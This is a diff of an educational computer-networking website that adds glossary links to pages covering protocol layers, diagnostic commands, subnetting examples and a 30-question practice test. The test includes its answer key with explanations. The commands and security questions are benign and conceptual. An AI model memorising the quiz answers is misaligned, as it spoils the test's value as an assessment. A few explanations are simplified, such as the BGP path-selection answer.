-- **Troubleshooting**, ping, traceroute, tcpdump, Wireshark
+- **Troubleshooting**, [ping](/glossary/), [traceroute](/glossary/), tcpdump, [Wireshark](/glossary/)
 
 ## Essential Commands
 
@@ -20263,7 +20263,7 @@ Every internet-connected application relies on networking infrastructure that mo
 | Command | Purpose | Example |
 | --------- | --------- | --------- |
 | `ping` | Test ICMP connectivity and latency | `ping -c 4 8.8.8.8` |
-| `traceroute` | Trace packet path through routers | `traceroute example.com` |
+| `traceroute` | Trace [packet](/glossary/) path through routers | `traceroute example.com` |
 | `nslookup` | Query DNS records | `nslookup example.com` |
 | `curl` | Test HTTP endpoints and headers | `curl -I https://example.com` |
 | `tcpdump` | Capture and analyse packets | `tcpdump -i eth0 port 443` |
@@ -20285,7 +20285,7 @@ Every internet-connected application relies on networking infrastructure that mo
 
 **Confusing OSI model layers:** The OSI model has 7 layers, and mixing them up leads to misconfigured networks. Remember the mnemonic: "Please Do Not Throw Sausage Pizza Away" (Physical, Data Link, Network, Transport, Session, Presentation, Application). Each layer has distinct responsibilities.
 
-**Forgetting to check subnet masks:** Incorrect subnet masks cause devices on different subnets to be unable to communicate, or allow broadcast storms across unintended network segments. Always verify CIDR notation and subnet calculations before deploying network changes.
+**Forgetting to check subnet masks:** Incorrect subnet masks cause devices on different subnets to be unable to communicate, or allow [broadcast](/glossary/) storms across unintended network segments. Always verify CIDR notation and subnet calculations before deploying network changes.
 
 **Using `ping` as the only diagnostic tool:** `ping` tests ICMP connectivity but does not reveal TCP/UDP issues, DNS resolution failures, or application-layer problems. Use `traceroute, tcpdump, nslookup`and `curl` alongside `ping` for comprehensive troubleshooting.
 
@@ -20320,7 +20320,7 @@ URL: https://networking.wyattau.com/intro/
 :::note[New to networking? Start here]
 Read **[Before You Begin: How the Layers Fit](/before-you-begin/)** first. It
 builds the layered model from the journey of one web page -- what each layer
-promises, what encapsulation is, and why TCP and UDP are two points on a
+promises, what [encapsulation](/glossary/) is, and why TCP and UDP are two points on a
 guarantee spectrum -- and ends with a self-test.
 :::
 
@@ -20332,12 +20332,12 @@ with certificate errors -- these are all networking problems that land on the sy
 Desk.
 
 Understanding networking is not optional. It is the substrate on which every distributed system
-Runs. When a microservice architecture adds latency proportional to the number of cross-service
-Calls, that is a networking problem. When a load balancer drops connections under load, that is a
-Networking problem. When a firewall rule blocks health checks but allows production traffic, that is
+Runs. When a microservice architecture adds [latency](/glossary/) proportional to the number of cross-service
+Calls, that is a networking problem. When a [load balancer](/glossary/) drops connections under load, that is a
+Networking problem. When a [firewall](/glossary/) rule blocks health checks but allows production traffic, that is
 A networking problem.
 
-This subject covers the protocol stack from layer 2 through layer 7, with emphasis on the protocols
+This subject covers the [protocol](/glossary/) stack from layer 2 through layer 7, with emphasis on the protocols
 you will encounter daily: IP, TCP, UDP, DNS, HTTP, and TLS. Each section includes practical
 Troubleshooting guidance because theoretical knowledge without diagnostic skill is useless in
 Production.
@@ -20348,7 +20348,7 @@ Network communication is organized into layers. Each layer provides services to 
 and relies on the layer below it. The two primary reference models are:
 
 - **OSI 7-layer model** -- a theoretical framework for understanding network functions
-- **TCP/IP 4-layer model** (DoD model) -- the practical model that the Internet actually uses
+- **TCP/IP 4-layer model** (DoD model) -- the practical model that the [Internet](/glossary/) actually uses
 
 ```mermaid
 graph TB
@@ -20368,7 +20368,7 @@ graph TB
 
 The Internet is not a single network. It is a collection of approximately 70,000+ autonomous systems
 (ASes) interconnected through peering agreements and transit relationships. Each AS is administered
-Independently, yet they all agree to exchange traffic using the Border Gateway Protocol (BGP).
+Independently, yet they all agree to exchange traffic using the Border [Gateway](/glossary/) Protocol (BGP).
 
 Traffic between two hosts traverses:
 
@@ -20377,7 +20377,7 @@ Traffic between two hosts traverses:
 3. **Transit network** -- backbone networks that carry traffic between ASes
 4. **Destination network** -- the target's access and edge networks
 
-Understanding this hierarchy matters because latency, packet loss, and routing policies differ at
+Understanding this hierarchy matters because latency, [packet](/glossary/) loss, and routing policies differ at
 each stage. A problem that looks like "the application is slow" may actually be a BGP route flap at
 A transit provider, or it may be a misconfigured MTU on a VPN tunnel.
 
@@ -20388,12 +20388,12 @@ A transit provider, or it may be a misconfigured MTU on a VPN tunnel.
 | Topic                 | Focus                                                     |
 | --------------------- | --------------------------------------------------------- |
 | OSI and TCP/IP Models | Reference models, encapsulation, layer violations         |
-| IP Addressing         | IPv4, IPv6, subnetting, CIDR, NAT, DHCP, ARP              |
+| IP Addressing         | [IPv4](/glossary/), [IPv6](/glossary/), subnetting, CIDR, NAT, DHCP, ARP              |
 | TCP and UDP           | Connection management, congestion control, flow control   |
 | DNS                   | Hierarchy, resolution, caching, DNSSEC, DoH/DoT           |
 | HTTP                  | HTTP/1.1, HTTP/2, HTTP/3, caching, REST                   |
 | TLS                   | Handshake, cipher suites, certificates, PKI               |
-| Network Tools         | tcpdump, Wireshark, curl, dig, ss, diagnostic methodology |
+| Network Tools         | tcpdump, [Wireshark](/glossary/), curl, dig, ss, diagnostic methodology |
 
 </div>
 
@@ -20502,7 +20502,7 @@ import { practiceQuestions } from '@/data/flashcards/networking/practice-network
 
 ### Example 1: Subnetting, CIDR Calculation
 
-**Problem:** Given the IP block 192.168.1.0/24, divide it into 4 equal subnets. List each subnet's address range, broadcast address, and number of usable hosts.
+**Problem:** Given the IP block 192.168.1.0/24, divide it into 4 equal subnets. List each subnet's address range, [broadcast](/glossary/) address, and number of usable hosts.
 
 **Solution:**
 
@@ -20528,7 +20528,7 @@ New prefix: /26 (64 addresses per subnet)
 
 ### Example 2: TCP Three-Way Handshake
 
-**Problem:** Trace the TCP connection establishment between a client (10.0.0.1:5000) and server (10.0.0.2:80). What flags are set in each step?
+**Problem:** Trace the TCP connection establishment between a client (10.0.0.1:5000) and [server](/glossary/) (10.0.0.2:80). What flags are set in each step?
 
 **Solution:**
 
@@ -20624,7 +20624,7 @@ Acknowledgment: 5001
 
 ## Intuition
 
-**Networking is about connecting systems and communicating data:** From Ethernet cables to the Internet, networking protocols define how data travels between devices. Understanding the protocol stack (TCP/IP model) is essential for troubleshooting and design.
+**Networking is about connecting systems and communicating data:** From [Ethernet](/glossary/) cables to the [Internet](/glossary/), networking protocols define how data travels between devices. Understanding the [protocol](/glossary/) stack (TCP/IP model) is essential for troubleshooting and design.
 
 **Why it matters:** Every internet-connected application depends on networking. Understanding protocols, addressing, and routing is essential for IT professionals and developers.
 
@@ -20632,7 +20632,7 @@ Acknowledgment: 5001
 
 ## Common Mistakes
 
-**Confusing OSI layers and their responsibilities:** The 7 OSI layers (Physical, Data Link, Network, Transport, Session, Presentation, Application) each have distinct roles. A common error is placing encryption at the Transport layer (it belongs at Presentation or Application), or assuming IP handles reliability (that is TCP's job at Transport).
+**Confusing OSI layers and their responsibilities:** The 7 OSI layers (Physical, Data Link, Network, Transport, Session, Presentation, Application) each have distinct roles. A common error is placing [encryption](/glossary/) at the Transport layer (it belongs at Presentation or Application), or assuming IP handles reliability (that is TCP's job at Transport).
 
 **Using classful subnetting when CIDR is standard:** Classful addressing (Class A/B/C with fixed masks) is obsolete. Modern networks use CIDR (Classless Inter-Domain Routing) with variable-length subnet masks. Confusing /24 with a Class C network leads to incorrect subnet calculations. Always work with CIDR notation.
 
@@ -20662,7 +20662,7 @@ URL: https://networking.wyattau.com/practice-test-mega/
 
 ## Computer Networking Practice Test, 30 Problems
 
-This practice test covers 30 problems across four major domains of computer networking: OSI Model and TCP/IP, Transport Protocols, Routing and DNS, and Network Security. Each problem tests conceptual understanding, protocol analysis, and real-world scenario reasoning. Work through all problems before checking the answer key.
+This practice test covers 30 problems across four major domains of computer networking: OSI Model and TCP/IP, Transport Protocols, Routing and DNS, and Network Security. Each problem tests conceptual understanding, [protocol](/glossary/) analysis, and real-world scenario reasoning. Work through all problems before checking the answer key.
 
 ## Instructions
 
@@ -20686,7 +20686,7 @@ This practice test covers 30 problems across four major domains of computer netw
 
 ### P1, Layer Identification
 
-At which OSI layer does a router operate?
+At which OSI layer does a [router](/glossary/) operate?
 
 | # | Option |
 | --- | --- |
@@ -20710,7 +20710,7 @@ When a host sends an HTTP request, in which order are the protocol headers added
 
 | # | Option |
 | --- | --- |
-| A | TCP → IP → Ethernet → HTTP |
+| A | TCP → IP → [Ethernet](/glossary/) → HTTP |
 | B | HTTP → TCP → IP → Ethernet |
 | C | Ethernet → IP → TCP → HTTP |
 | D | IP → TCP → HTTP → Ethernet |
@@ -20718,7 +20718,7 @@ When a host sends an HTTP request, in which order are the protocol headers added
 
 **Correct: B** (index 1)
 
-Data flows down the protocol stack. The application adds HTTP headers, the transport layer adds TCP headers, the network layer adds IP headers, and the data link layer adds Ethernet headers (and trailers). This is encapsulation, each layer wraps the data from the layer above.
+Data flows down the protocol stack. The application adds HTTP headers, the transport layer adds TCP headers, the network layer adds IP headers, and the data link layer adds Ethernet headers (and trailers). This is [encapsulation](/glossary/), each layer wraps the data from the layer above.
 
 `easy`1 mark
 
@@ -20732,7 +20732,7 @@ What is the Protocol Data Unit (PDU) at the Transport layer?
 | --- | --- |
 | A | Bit |
 | B | Frame |
-| C | Packet |
+| C | [Packet](/glossary/) |
 | D | Segment |
 | E | Datagram |
 
@@ -20751,7 +20751,7 @@ Which TCP/IP layer corresponds to OSI layers 5, 6, and 7?
 | # | Option |
 | --- | --- |
 | A | Link layer |
-| B | Internet layer |
+| B | [Internet](/glossary/) layer |
 | C | Transport layer |
 | D | Application layer |
 | E | Session layer |
@@ -20778,7 +20778,7 @@ A device receives a frame with a destination MAC address that is not in its forw
 
 **Correct: C** (index 2)
 
-When a switch receives a frame with an unknown destination MAC, it floods the frame out all ports except the source port. This is how switches learn MAC addresses, they observe the source MAC on incoming frames and build their forwarding table.
+When a [switch](/glossary/) receives a frame with an unknown destination MAC, it floods the frame out all ports except the source port. This is how switches learn MAC addresses, they observe the source MAC on incoming frames and build their forwarding table.
 
 `medium`1 mark
 
@@ -20786,7 +20786,7 @@ When a switch receives a frame with an unknown destination MAC, it floods the fr
 
 ### P6, ARP Purpose
 
-What is the primary purpose of ARP (Address Resolution Protocol)?
+What is the primary purpose of [ARP (Address Resolution Protocol)](/glossary/)?
 
 | # | Option |
 | --- | --- |
@@ -20818,7 +20818,7 @@ A host has IP address 192.168.10.67 with subnet mask 255.255.255.192. How many u
 
 **Correct: A** (index 0)
 
-255.255.255.192 = /26 (26 network bits). Host bits = 32 - 26 = 6. Total addresses = 2^6 = 64. Usable hosts = 64 - 2 = 62 (subtract network address and broadcast address). The subnet is 192.168.10.64/26 with host range .65 to .126.
+255.255.255.192 = /26 (26 network bits). Host bits = 32 - 26 = 6. Total addresses = 2^6 = 64. Usable hosts = 64 - 2 = 62 (subtract network address and [broadcast](/glossary/) address). The subnet is 192.168.10.64/26 with host range .65 to .126.
 
 `medium`1 mark
 
@@ -20826,7 +20826,7 @@ A host has IP address 192.168.10.67 with subnet mask 255.255.255.192. How many u
 
 ### P8, IPv6 Address Size
 
-What is the size of an IPv6 address?
+What is the size of an [IPv6](/glossary/) address?
 
 | # | Option |
 | --- | --- |
@@ -20838,7 +20838,7 @@ What is the size of an IPv6 address?
 
 **Correct: C** (index 2)
 
-IPv6 addresses are 128 bits, written as eight groups of four hexadecimal digits separated by colons. This provides approximately 3.4 × 10^38 unique addresses, enough for every device on Earth. IPv4 addresses are only 32 bits (approximately 4.3 billion).
+IPv6 addresses are 128 bits, written as eight groups of four [hexadecimal](/glossary/) digits separated by colons. This provides approximately 3.4 × 10^38 unique addresses, enough for every device on Earth. [IPv4](/glossary/) addresses are only 32 bits (approximately 4.3 billion).
 
 `easy`1 mark
 
@@ -20860,7 +20860,7 @@ What is the correct sequence of the TCP three-way handshake?
 
 **Correct: A** (index 0)
 
-The TCP three-way handshake: (1) Client sends SYN (synchronise), (2) Server responds with SYN-ACK (synchronise-acknowledge), (3) Client sends ACK (acknowledge). After this, the connection is established and data can flow bidirectionally.
+The TCP three-way handshake: (1) Client sends SYN (synchronise), (2) [Server](/glossary/) responds with SYN-ACK (synchronise-acknowledge), (3) Client sends ACK (acknowledge). After this, the connection is established and data can flow bidirectionally.
 
 `easy`1 mark
 
@@ -21010,7 +21010,7 @@ HTTPS uses port 443. HTTP uses port 80. SSH uses port 22. SMTP uses port 25. DNS
 
 ### P17, Default Gateway Purpose
 
-What is the purpose of a default gateway?
+What is the purpose of a default [gateway](/glossary/)?
 
 | # | Option |
 | --- | --- |
@@ -21055,9 +21055,9 @@ Which attribute does BGP use as the primary path selection criterion?
 | # | Option |
 | --- | --- |
 | A | Hop count |
-| B | Highest bandwidth |
+| B | Highest [bandwidth](/glossary/) |
 | C | AS-path length |
-| D | Lowest latency |
+| D | Lowest [latency](/glossary/) |
 | E | Round-trip time |
 
 **Correct: C** (index 2)
@@ -21070,7 +21070,7 @@ BGP primarily selects paths based on AS-path length, shorter paths are preferred
 
 ### P20, DNS Resolution Steps
 
-In order, what are the correct steps of a DNS lookup?
+In order, what are the correct steps of a [DNS lookup](/glossary/)?
 
 | # | Option |
 | --- | --- |
@@ -21142,7 +21142,7 @@ What type of routing protocol is OSPF?
 
 **Correct: C** (index 2)
 
-OSPF (Open Shortest Path First) is a link-state routing protocol. Each router builds a complete topology map of the network and computes shortest paths using Dijkstra's algorithm. Distance-vector protocols (RIP) share routing tables with neighbours. BGP is path-vector.
+[OSPF (Open Shortest Path First)](/glossary/) is a link-state routing protocol. Each router builds a complete [topology](/glossary/) map of the network and computes shortest paths using Dijkstra's algorithm. Distance-vector protocols (RIP) share routing tables with neighbours. BGP is path-vector.
 
 `medium`1 mark
 
@@ -21157,7 +21157,7 @@ What does the TLS handshake accomplish?
 | # | Option |
 | --- | --- |
 | A | Assigns IP addresses to clients |
-| B | Establishes a secure channel with encryption, authentication, and integrity |
+| B | Establishes a secure channel with [encryption](/glossary/), [authentication](/glossary/), and integrity |
 | C | Routes packets through secure tunnels |
 | D | Compresses data for faster transmission |
 | E | Authenticates users via passwords |
@@ -21212,7 +21212,7 @@ Certificate verification: (1) The server presents its certificate, (2) The brows
 
 ### P27, Firewall Types
 
-Which firewall type inspects the actual content of network packets beyond headers?
+Which [firewall](/glossary/) type inspects the actual content of network packets beyond headers?
 
 | # | Option |
 | --- | --- |
@@ -21224,7 +21224,7 @@ Which firewall type inspects the actual content of network packets beyond header
 
 **Correct: C** (index 2)
 
-Packet-filtering firewalls inspect IP/TCP/UDP headers. Stateful firewalls track connection state. Application-layer firewalls (proxies) inspect the payload content, they can block specific HTTP requests, filter malware, and enforce application-level policies. Next-generation firewalls combine all three.
+Packet-filtering firewalls inspect IP/TCP/UDP headers. Stateful firewalls track connection state. Application-layer firewalls (proxies) inspect the [payload](/glossary/) content, they can block specific HTTP requests, filter malware, and enforce application-level policies. Next-generation firewalls combine all three.
 
 `medium`1 mark
 
@@ -21260,7 +21260,7 @@ What is a distributed denial-of-service (DDoS) attack?
 | B | Multiple compromised systems flooding a target with traffic to overwhelm it |
 | C | Intercepting communication between two parties |
 | D | Injecting malicious code into a web application |
-| E | Stealing credentials through phishing |
+| E | Stealing credentials through [phishing](/glossary/) |
 
 **Correct: B** (index 1)
 
